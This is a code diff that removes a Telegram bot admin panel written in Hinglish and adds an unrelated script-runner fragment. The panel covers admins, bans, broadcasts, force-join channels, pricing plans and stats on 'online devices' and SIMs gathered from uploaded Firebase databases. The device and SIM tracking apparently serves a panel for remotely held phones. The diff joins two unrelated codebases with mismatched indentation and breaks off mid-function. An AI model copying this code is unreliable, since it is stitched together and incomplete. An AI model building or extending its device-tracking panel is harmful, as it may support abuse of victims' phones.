-        f"{em(EMOJI_WARNING, '⚠️')} Skipped (Duplicates) : <b>{skipped_count}</b>\n"
-        f"{em(EMOJI_STAR, '📊')} Total Firebase DBs  : <b>{len(fbs)}</b>",
-        reply_markup=fb_menu_kb(load()),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_firebase_file))
-async def owner_fb_add_file_invalid(msg: Message):
-    await msg.answer(f"{em(EMOJI_CROSS, '❌')} Kripya ek valid `.txt` document file upload karein!", parse_mode="HTML")
-
-@dp.callback_query(F.data.startswith("owner:fb:del:"))
-async def owner_fb_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    parts = cq.data.split(":")
-    fb_id = parts[3]
-    page = int(parts[4]) if len(parts) > 4 else 0
-
-    d["firebases"] = [fb for fb in d["firebases"] if fb["id"] != fb_id]
-    save(d)
-    global CACHED_DEVICES, FB_DEVICE_COUNTS
-    CACHED_DEVICES = [dev for dev in CACHED_DEVICES if dev.get("fb_id") != fb_id]
-    FB_DEVICE_COUNTS.pop(fb_id, None)
-    await cq.answer("🗑 Removed!")
-    d = load()
-    await cq.message.edit_text(
-        f"{em(EMOJI_FIRE, '🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d['firebases'])}</b>",
-        reply_markup=fb_menu_kb(d, page),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:stats")
-async def owner_stats_cb(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await cq.answer("⏳ Fetching...")
-
-    current_fb_ids = {fb["id"] for fb in d.get("firebases", [])}
-    global CACHED_DEVICES, FB_DEVICE_COUNTS
-    CACHED_DEVICES = [dev for dev in CACHED_DEVICES if dev.get("fb_id") in current_fb_ids]
-    stale = [k for k in FB_DEVICE_COUNTS if k not in current_fb_ids]
-    for k in stale:
-        FB_DEVICE_COUNTS.pop(k, None)
-
-    devices = get_cached_devices()
-    if not devices:
-        devices = await get_all_online_devices(d)
-
-    stats_text = api_stats_text(d)
-    dev_lines = [f"\n{em(EMOJI_CHECK, '🟢')} <b>Online Devices ({len(devices)})</b>\n"]
-    if not devices:
-        dev_lines.append(f"  {em(EMOJI_WARNING, '😴')} Koi device online nahi")
-    for dv in devices:
-        dev_lines.append(
-            f"  {em(EMOJI_PHONE, '📱')} <b>{dv['dev_name'][:20]}</b>\n"
-            f"     {em(EMOJI_FIRE, '🔥')} {dv['fb_label'][:25]}\n"
-            f"     {em(EMOJI_STAR, '📶')} SIMs: {len(dv['sims']) or 1}"
-        )
-    full = stats_text + "\n" + "\n".join(dev_lines)
-
-    if len(full) > 4000:
-        full = full[:3990] + "\n<i>...truncated</i>"
-
-    await cq.message.edit_text(
-        full,
-        reply_markup=kb([
-            (f"{sc('refresh')}", "owner:stats"),
-            (f"{sc('back')}", "owner:home")
-        ]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:owners:menu")
-async def owner_owners_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    owners = d.get("owners", [])
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROWN, '👑')} <b>Super Admins</b>\n\nTotal: <b>{len(owners)}/6</b>",
-        reply_markup=owners_menu_kb(d),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:owners:add")
-async def owner_owners_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    if len(d.get("owners", [])) >= 6:
-        await cq.answer("❌ Max 6!", show_alert=True)
-        return
-    await state.set_state(S.add_owner)
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROWN, '👑')} <b>Add Super Admin</b>\n\nSuper Admin Chat ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:owners:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_owner))
-async def owner_owners_add_done(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        new_id = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid Chat ID bhejo.", parse_mode="HTML")
-        return
-    if is_owner(new_id, d):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Already super admin!", reply_markup=owners_menu_kb(d), parse_mode="HTML")
-        return
-    if len(d.get("owners", [])) >= 6:
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Max 6!", reply_markup=owners_menu_kb(d), parse_mode="HTML")
-        return
-    d["owners"].append(new_id)
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Super Admin Added!</b>\n<code>{new_id}</code>",
-        reply_markup=owners_menu_kb(load()),
-        parse_mode="HTML"
-    )
-    try:
-        await msg.bot.send_message(new_id, f"{em(EMOJI_CROWN, '🔱')} <b>Aapko Super Admin bana diya gaya!</b>\n/start karein.", parse_mode="HTML")
-    except: pass
-
-@dp.callback_query(F.data.startswith("owner:owners:del:"))
-async def owner_owners_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    del_id = int(cq.data.split("owner:owners:del:", 1)[1])
-    if not is_owner(uid, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    if del_id == MAIN_OWNER or del_id in SUPER_ADMINS:
-        await cq.answer("❌ Main owner / Hardcoded Super Admin remove nahi ho sakta!", show_alert=True)
-        return
-    if del_id in d["owners"]:
-        d["owners"].remove(del_id)
-        save(d)
-        await cq.answer("🗑 Removed!")
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROWN, '👑')} <b>Owners</b>\n\nTotal: <b>{len(d['owners'])}/6</b>",
-        reply_markup=owners_menu_kb(d),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:admins:menu")
-async def owner_admins_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    admins = d.get("admins", [])
-    await cq.message.edit_text(
-        f"{em(EMOJI_SHIELD, '🛡')} <b>Admins</b>\n\nTotal: <b>{len(admins)}</b>",
-        reply_markup=admins_menu_kb(d),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:admins:add")
-async def owner_admins_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.add_admin)
-    await cq.message.edit_text(
-        f"{em(EMOJI_SHIELD, '🛡')} <b>Add Admin</b>\n\nTelegram User ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:admins:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_admin))
-async def owner_admins_add_done(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        new_id = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid ID bhejo.", parse_mode="HTML")
-        return
-    if new_id in d.get("admins", []) or is_owner(new_id, d):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Already admin/owner!", reply_markup=admins_menu_kb(d), parse_mode="HTML")
-        return
-    d["admins"].append(new_id)
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Admin Added!</b>\n<code>{new_id}</code>",
-        reply_markup=admins_menu_kb(load()),
-        parse_mode="HTML"
-    )
-    try:
-        await msg.bot.send_message(new_id, f"{em(EMOJI_SHIELD, '🛡')} <b>Aapko Admin bana diya gaya!</b>\n/start karein.", parse_mode="HTML")
-    except: pass
-
-@dp.callback_query(F.data.startswith("owner:admins:del:"))
-async def owner_admins_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    del_id = int(cq.data.split("owner:admins:del:", 1)[1])
-    if not is_owner(uid, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    if del_id in d.get("admins", []):
-        d["admins"].remove(del_id)
-        save(d)
-        await cq.answer("🗑 Removed!")
-    await cq.message.edit_text(
-        f"{em(EMOJI_SHIELD, '🛡')} <b>Admins</b>\n\nTotal: <b>{len(d['admins'])}</b>",
-        reply_markup=admins_menu_kb(d),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data.in_(["owner:free:on", "owner:free:off"]))
-async def owner_free_toggle(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    d["free_mode"] = (cq.data == "owner:free:on")
-    save(d)
-    d = load()
-    mode = "🟢 FREE MODE ON" if d["free_mode"] else "🔴 Approval Required"
-    await cq.answer(f"Done! {mode}", show_alert=True)
-    try:
-        await cq.message.edit_text(owner_panel_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
-    except TelegramBadRequest: pass
-
-@dp.callback_query(F.data.in_(["owner:users:list", "admin:users:list"]))
-async def panel_users_list(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    prefix = "owner" if is_owner(uid, d) else "admin"
-    if not is_admin(uid, d):
-        await cq.answer("🚫 Access Denied!", show_alert=True)
-        return
-    text, markup = users_list_kb(d, prefix, 0)
-    await cq.message.edit_text(text, reply_markup=markup, parse_mode="HTML")
-
-@dp.callback_query(F.data.regexp(r"^(owner|admin):users:pg:(\d+)$"))
-async def panel_users_page(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    if not is_admin(uid, d):
-        await cq.answer("🚫 Access Denied!", show_alert=True)
-        return
-    parts = cq.data.split(":")
-    prefix = parts[0]
-    page = int(parts[3])
-    text, markup = users_list_kb(d, prefix, page)
-    await cq.message.edit_text(text, reply_markup=markup, parse_mode="HTML")
-
-@dp.callback_query(F.data.in_(["owner:ban", "admin:ban"]))
-async def panel_ban_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Access Denied!", show_alert=True)
-        return
-    await state.set_state(S.ban_user)
-    back = "owner:home" if is_owner(cq.from_user.id, d) else "admin:home"
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROSS, '🚫')} <b>Ban User</b>\n\nUser ka Telegram ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", back)]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.ban_user))
-async def panel_ban_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_admin(uid, d):
-        await state.clear()
-        return
-    try:
-        ban_id = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid ID bhejo.", parse_mode="HTML")
-        return
-    if is_owner(ban_id, d) or is_admin(ban_id, d):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Admin/Owner ko ban nahi kar sakte!", parse_mode="HTML")
-        return
-    if ban_id not in d.get("banned", []):
-        d.setdefault("banned", []).append(ban_id)
-        save(d)
-    await state.clear()
-    back_kb = owner_kb(d) if is_owner(uid, d) else admin_kb(d)
-    await msg.answer(
-        f"{em(EMOJI_CROSS, '🚫')} <b>Ban ho gaya!</b>\n<code>{ban_id}</code>",
-        reply_markup=back_kb,
-        parse_mode="HTML"
-    )
-    try:
-        await msg.bot.send_message(ban_id, f"{em(EMOJI_CROSS, '🚫')} Aapko ban kar diya gaya. Admin se contact karein.", parse_mode="HTML")
-    except: pass
-
-@dp.callback_query(F.data.in_(["owner:unban:menu", "admin:unban:menu"]))
-async def panel_unban_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Access Denied!", show_alert=True)
-        return
-    banned = d.get("banned", [])
-    if not banned:
-        await cq.answer("✅ Koi banned nahi!", show_alert=True)
-        return
-    prefix = "owner" if is_owner(cq.from_user.id, d) else "admin"
-    await cq.message.edit_text(
-        f"{em(EMOJI_CHECK, '🔓')} <b>Unban User</b>\n\nBanned: <b>{len(banned)}</b>",
-        reply_markup=unban_menu_kb(d, prefix),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data.regexp(r"^(owner|admin):unban:do:(\d+)$"))
-async def panel_unban_do(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    if not is_admin(uid, d):
-        await cq.answer("🚫 Access Denied!", show_alert=True)
-        return
-    ban_id = int(cq.data.split(":")[-1])
-    if ban_id in d.get("banned", []):
-        d["banned"].remove(ban_id)
-        save(d)
-    await cq.answer(f"✅ {ban_id} unban ho gaya!", show_alert=True)
-    back_text = owner_panel_text(d) if is_owner(uid, d) else admin_panel_text(d)
-    back_kb = owner_kb(d) if is_owner(uid, d) else admin_kb(d)
-    await cq.message.edit_text(back_text, reply_markup=back_kb, parse_mode="HTML")
-    try:
-        await cq.bot.send_message(ban_id, f"{em(EMOJI_CHECK, '✅')} Aapka ban hata diya gaya. /start karein.", parse_mode="HTML")
-    except: pass
-
-@dp.callback_query(F.data.in_(["owner:broadcast", "admin:broadcast"]))
-async def panel_broadcast_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Access Denied!", show_alert=True)
-        return
-    await state.set_state(S.broadcast)
-    back = "owner:home" if is_owner(cq.from_user.id, d) else "admin:home"
-    await cq.message.edit_text(
-        f"{em(EMOJI_BELL, '📢')} <b>Broadcast</b>\n\nJo message bhejni hai woh type karo:",
-        reply_markup=kb([(f"{sc('cancel')}", back)]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.broadcast))
-async def panel_broadcast_do(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_admin(uid, d):
-        await state.clear()
-        return
-    await state.clear()
-    users = d.get("users", {})
-    wait = await msg.answer(f"{em(EMOJI_BELL, '📤')} Broadcasting to <b>{len(users)}</b> users...", parse_mode="HTML")
-    ok = 0
-    fail = 0
-    for uid_str in users:
-        try:
-            target = int(uid_str)
-            if msg.text:
-                bcast_text = f"{em(EMOJI_BELL, '📢')} <b>Broadcast</b>\n\n{msg.text}"
-                await msg.bot.send_message(target, bcast_text, parse_mode="HTML")
-            else:
-                await msg.copy_to(target)
-            ok += 1
-        except Exception:
-            fail += 1
-        await asyncio.sleep(0.05)
-    await wait.delete()
-    back_kb = owner_kb(d) if is_owner(uid, d) else admin_kb(d)
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Broadcast Done!</b>\n\n{em(EMOJI_CHECK, '✅')} Delivered: <b>{ok}</b>\n{em(EMOJI_CROSS, '❌')} Failed: <b>{fail}</b>",
-        reply_markup=back_kb,
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:export_script")
-async def owner_export_script(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await cq.answer("📤 Exporting...")
-    try:
-        script_path = os.path.abspath(__file__)
         if not os.path.exists(script_path):
-            script_path = _DATA_FILE.replace(".json", ".py")
-            if not os.path.exists(script_path):
-                script_path = "ansh_bot_v3.4_premium.py"
-        await cq.message.reply_document(
-            document=FSInputFile(script_path),
-            caption=f"{em(EMOJI_GEAR, '📤')} <b>Script Export</b> — <i>{_VERSION}</i>",
-            parse_mode="HTML"
-        )
-    except Exception as e:
-        await cq.answer(f"❌ Export failed: {str(e)[:40]}", show_alert=True)
+             bot.reply_to(message_obj_for_reply, f"❌ Error: Script '{file_name}' not found at '{script_path}'!")
+             logger.error(f"Script not found: {script_path} for user {script_owner_id}")
+             if script_owner_id in user_files:
+                 user_files[script_owner_id] = [f for f in user_files.get(script_owner_id, []) if f[0] != file_name]
+             remove_user_file_db(script_owner_id, file_name)
+             return
 
-@dp.callback_query(F.data.in_(["admin:home", "admin:refresh"]))
-async def admin_home(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin Only!", show_alert=True)
-        return
-    try:
-        await cq.message.edit_text(admin_panel_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
-    except TelegramBadRequest: pass
+        if attempt == 1:
+            check_command = [sys.executable, script_path]
+            logger.info(f"Running Python pre-check: {' '.join(check_command)}")
+            check_proc = None
+            try:
+                check_proc = subprocess.Popen(check_command, cwd=user_folder, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True, encoding='utf-8', errors='ignore')
+                stdout, stderr = check_proc.communicate(timeout=5)
+                return_code = check_proc.returncode
+                logger.info(f"Python Pre-check early. RC: {return_code}. Stderr: {stderr[:200]}...")
+                if return_code != 0 and stderr:
+                    match_py = re.search(r"ModuleNotFoundError: No module named '(.+?)'", stderr)
+                    if match_py:
+                        module_name = match_py.group(1).strip().strip("'\"")
+                        logger.info(f"Detected missing Python module: {module_name}")
+                        if attempt_install_pip(module_name, message_obj_for_reply):
+                            logger.info(f"Install OK for {module_name}. Retrying run_script...")
+                            bot.reply_to(message_obj_for_reply, f"🔄 Install successful. Retrying '{file_name}'...")
+                            time.sleep(2)
+                            threading.Thread(target=run_script, args=(script_path, script_owner_id, user_folder, file_name, message_obj_for_reply, attempt + 1)).start()
+                            return
+                        else:
+                            bot.reply_to(message_obj_for_reply, f"❌ Install failed. Cannot run '{file_name}'.")
+                            return
+                    else:
+                         error_summary = stderr[:500]
+                         bot.reply_to(message_obj_for_reply, f"❌ Error in script pre-check for '{file_name}':\n```\n{error_summary}\n```\nFix the script.", parse_mode='Markdown')
+                         return
+            except subprocess.TimeoutExpired:
+                logger.info("Python Pre-check timed out (>5s), imports likely OK. Killing check process.")
+                if check_proc and check_proc.poll() is None: check_proc.kill(); check_proc.communicate()
+                logger.info("Python Check process killed. Proceeding to long run.")
+            except FileNotFoundError:
+                 logger.error(f"Python interpreter not found: {sys.executable}")
+                 bot.reply_to(message_obj_for_reply, f"❌ Error: Python interpreter '{sys.executable}' not found.")
+                 return
+            except Exception as e:
+                 logger.error(f"Error in Python pre-check for {script_key}: {e}", exc_info=True)
+                 bot.reply_to(message_obj_for_reply, f"❌ Unexpected error in script pre-check for '{file_name}': {e}")
+                 return
+            finally:
+                 if check_proc and check_proc.poll() is None:
+                     logger.warning(f"Python Check process {check_proc.pid} still running. Killing.")
+                     check_proc.kill(); check_proc.communicate()
 
-@dp.callback_query(F.data == "admin:stats")
-async def admin_stats_cb(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin Only!", show_alert=True)
-        return
-    await cq.answer("⏳ Fetching...")
-
-    current_fb_ids = {fb["id"] for fb in d.get("firebases", [])}
-    global CACHED_DEVICES, FB_DEVICE_COUNTS
-    CACHED_DEVICES = [dev for dev in CACHED_DEVICES if dev.get("fb_id") in current_fb_ids]
-    stale = [k for k in FB_DEVICE_COUNTS if k not in current_fb_ids]
-    for k in stale:
-        FB_DEVICE_COUNTS.pop(k, None)
-
-    devices = get_cached_devices()
-    if not devices:
-        devices = await get_all_online_devices(d)
-
-    stats_text = api_stats_text(d)
-    dev_lines = [f"\n{em(EMOJI_CHECK, '🟢')} <b>Online Devices ({len(devices)})</b>\n"]
-    if not devices:
-        dev_lines.append(f"  {em(EMOJI_WARNING, '😴')} Koi device online nahi")
-    for dv in devices:
-        dev_lines.append(f"  {em(EMOJI_PHONE, '📱')} <b>{dv['dev_name'][:20]}</b> — {em(EMOJI_FIRE, '🔥')} {dv['fb_label'][:20]}")
-    full = stats_text + "\n" + "\n".join(dev_lines)
-
-    if len(full) > 4000:
-        full = full[:3990] + "\n<i>...truncated</i>"
-
-    await cq.message.edit_text(
-        full,
-        reply_markup=kb([
-            (f"{sc('refresh')}", "admin:stats"),
-            (f"{sc('back')}", "admin:home")
-        ]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:fj:menu")
-async def owner_fj_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    fj = d.get("force_join", {})
-    channels = fj.get("channels", [])
-    status = f"{em(EMOJI_CHECK, '🟢')} ON" if fj.get("enabled") else f"{em(EMOJI_CROSS, '🔴')} OFF"
-
-    text = f"{em(EMOJI_BELL, '🔗')} <b>Force Join Settings</b>\n\nStatus: {status}\nChannels: <b>{len(channels)}</b>\n\n"
-    for ch in channels:
-        req = f"{em(EMOJI_CHECK, '✅')} Required" if ch.get("required", True) else f"{em(EMOJI_CROSS, '❌')} Optional"
-        text += f"• {ch.get('title', 'Channel')} (<code>{ch['id']}</code>)\n  {req} | {ch['link']}\n\n"
-
-    rows = [
-        [btn("ᴀᴅᴅ ᴄʜᴀɴɴᴇʟ", "owner:fj:add", EMOJI_CHECK, "➕")],
-        [btn("ʀᴇᴍᴏᴠᴇ ᴄʜᴀɴɴᴇʟ", "owner:fj:remove", EMOJI_CROSS, "🗑")],
-        [InlineKeyboardButton(
-            text=f"🟢 {sc('enable')}" if not fj.get("enabled") else f"🔴 {sc('disable')}",
-            callback_data="owner:fj:toggle"
-        )],
-        [btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")]
-    ]
-    await cq.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
-
-@dp.callback_query(F.data == "owner:fj:add")
-async def owner_fj_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.fj_add_channel)
-    await cq.message.edit_text(
-        f"{em(EMOJI_BELL, '🔗')} <b>Add Force Join Channel</b>\n\n"
-        f"{sc('step 1/2')}: Channel/Group ka Telegram ID bhejo:\n"
-        f"<i>Example: -1001234567890</i>\n\n"
-        f"<b>Note:</b> Bot ko us channel/group mein admin hona chahiye.",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:fj:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.fj_add_channel))
-async def owner_fj_add_channel(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        ch_id = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid channel ID bhejo (numbers only, e.g. -100xxx).", parse_mode="HTML")
-        return
-    await state.update_data(fj_channel_id=ch_id)
-    await state.set_state(S.fj_add_link)
-    await msg.answer(
-        f"{em(EMOJI_BELL, '🔗')} <b>{sc('step 2/2')}</b>\n\n"
-        f"Channel/Group ka invite link bhejo:\n"
-        f"<i>Example: https://t.me/+AbCdEfGhIjK</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:fj:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.fj_add_link))
-async def owner_fj_add_link(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    link = msg.text.strip()
-    if not link.startswith("http"):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid link bhejo (https:// se start hona chahiye).", parse_mode="HTML")
-        return
-
-    fsmd = await state.get_data()
-    ch_id = str(fsmd.get("fj_channel_id"))
-
-    try:
-        chat = await msg.bot.get_chat(int(ch_id))
-        title = chat.title or "Channel"
-    except:
-        title = "Channel"
-
-    channels = d.setdefault("force_join", {}).setdefault("channels", [])
-    channels = [c for c in channels if str(c["id"]) != ch_id]
-    channels.append({"id": ch_id, "link": link, "title": title, "required": True})
-    d["force_join"]["channels"] = channels
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Channel Added!</b>\n\n{em(EMOJI_BELL, '📢')} {title}\n{em(EMOJI_GEAR, '🔗')} {link}",
-        reply_markup=kb([(f"{sc('back')}", "owner:fj:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:fj:remove")
-async def owner_fj_remove_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    channels = d.get("force_join", {}).get("channels", [])
-    if not channels:
-        await cq.answer("❌ Koi channel nahi hai!", show_alert=True)
-        return
-
-    rows = []
-    for ch in channels:
-        rows.append([btn(f"{ch.get('title', 'Channel')[:25]}", f"owner:fj:del:{ch['id']}", EMOJI_CROSS, "🗑")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:fj:menu", EMOJI_GEAR, "🔙")])
-
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROSS, '🗑')} <b>Remove Channel</b>\n\nKaunsa channel hataana hai?",
-        reply_markup=InlineKeyboardMarkup(inline_keyboard=rows),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data.startswith("owner:fj:del:"))
-async def owner_fj_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    ch_id = cq.data.split("owner:fj:del:", 1)[1]
-    channels = d.get("force_join", {}).get("channels", [])
-    d["force_join"]["channels"] = [c for c in channels if str(c["id"]) != ch_id]
-    save(d)
-    await cq.answer("🗑 Channel removed!")
-    await owner_fj_menu(cq, state)
-
-@dp.callback_query(F.data == "owner:fj:toggle")
-async def owner_fj_toggle(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    fj = d.setdefault("force_join", {})
-    fj["enabled"] = not fj.get("enabled", False)
-    save(d)
-    status = "ENABLED" if fj["enabled"] else "DISABLED"
-    await cq.answer(f"Force Join {status}!", show_alert=True)
-    await owner_fj_menu(cq, state)
-
-@dp.callback_query(F.data == "owner:pricing:menu")
-async def owner_pricing_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    plans = d.get("pricing", {}).get("plans", [])
-
-    text = f"{em(EMOJI_MONEY, '💳')} <b>Pricing Plans</b>\n\nTotal Plans: <b>{len(plans)}</b>\n\n"
-    for i, plan in enumerate(plans, 1):
-        text += f"{i}. <b>{plan['name']}</b>\n   {em(EMOJI_MONEY, '💰')} {plan['price']} {plan.get('currency', 'INR')} = {plan['credits']} credits\n   {em(EMOJI_GEAR, '🔗')} {plan['payment_link']}\n\n"
-
-    rows = [
-        [btn("ᴀᴅᴅ ᴘʟᴀɴ", "owner:pricing:add", EMOJI_CHECK, "➕")],
-        [btn("ʀᴇᴍᴏᴠᴇ ᴘʟᴀɴ", "owner:pricing:remove", EMOJI_CROSS, "🗑")],
-        [btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")]
-    ]
-    await cq.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
-
-@dp.callback_query(F.data == "owner:pricing:add")
-async def owner_pricing_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.add_plan_name)
-    await cq.message.edit_text(
-        f"{em(EMOJI_MONEY, '💳')} <b>Add Pricing Plan</b>\n\n{sc('step 1/4')}: Plan ka naam bhejo:\n<i>Example: Basic Plan</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:pricing:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_plan_name))
-async def owner_pricing_name(msg: Message, state: FSMContext):
-    if not is_owner(msg.from_user.id, load()):
-        await state.clear()
-        return
-    await state.update_data(plan_name=msg.text.strip())
-    await state.set_state(S.add_plan_price)
-    await msg.answer(
-        f"{em(EMOJI_MONEY, '💳')} <b>{sc('step 2/4')}</b>\n\nPrice bhejo:\n<i>Example: 50</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:pricing:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_plan_price))
-async def owner_pricing_price(msg: Message, state: FSMContext):
-    if not is_owner(msg.from_user.id, load()):
-        await state.clear()
-        return
-    try:
-        price = float(msg.text.strip())
-        await state.update_data(plan_price=price)
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid price bhejo (numbers only).", parse_mode="HTML")
-        return
-    await state.set_state(S.add_plan_credits)
-    await msg.answer(
-        f"{em(EMOJI_MONEY, '💳')} <b>{sc('step 3/4')}</b>\n\nKitne credits dena hai?\n<i>Example: 100</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:pricing:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_plan_credits))
-async def owner_pricing_credits(msg: Message, state: FSMContext):
-    if not is_owner(msg.from_user.id, load()):
-        await state.clear()
-        return
-    try:
